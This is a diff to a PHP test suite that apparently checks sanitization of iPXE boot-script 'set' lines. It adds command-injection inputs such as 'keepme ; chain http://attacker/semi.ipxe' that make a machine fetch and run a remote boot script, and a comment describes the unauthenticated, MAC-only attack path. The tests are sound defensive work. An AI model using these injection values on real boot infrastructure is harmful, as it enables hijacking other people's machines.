@@ -992,7 +992,7 @@ $checks = [
      * generateIpxeItems() emits host and inventory columns as `set` lines,
      * and service/inventory.php authenticates by MAC alone -- so anyone who
      * knows a MAC can write those columns. iPXE separates commands on a
-     * newline and on `&&`/`||`, so an unsanitized value is an
+     * newline and on `&&`/`||`/`;`, so an unsanitized value is an
      * unauthenticated command injection into the boot script of someone
      * else's machine, emitted above the menu where it runs before the user
      * sees anything.
@@ -1013,6 +1013,11 @@ $checks = [
                 'description2' => 'keepme && chain http://attacker/andand.ipxe',
                 'description3' => 'keepme || chain http://attacker/oror.ipxe',
                 'description4' => 'keepme ${boot-url}',
+                'description5' => 'keepme ; chain http://attacker/semi.ipxe',
+                'description6' => 'keepme ;& chain http://attacker/semiand.ipxe',
+                'description8' => 'keepme; and this',
+                'description9' => 'keepme ;${} ; ;| chain http://attacker/many.ipxe',
+                'description7' => 'keepme \\ \\',
             ],
         ],
         'expectLine' => [
@@ -1020,12 +1025,20 @@ $checks = [
             'set description2 keepme',
             'set description3 keepme',
             'set description4 keepme',
+            'set description5 keepme',
+            'set description6 keepme',
+            "\nset description7 keepme\n",
+            "\nset description8 keepme; and this\n",
+            'set description9 keepme',
         ],
         'refuteLine' => [
             "\nchain http://attacker/newline.ipxe",
             '&& chain http://attacker/andand.ipxe',
             '|| chain http://attacker/oror.ipxe',
             'set description4 keepme ${boot-url}',
+            '; chain http://attacker/semi.ipxe',
+            '; chain http://attacker/semiand.ipxe',
+            '; chain http://attacker/many.ipxe',
         ],
     ],
     /*
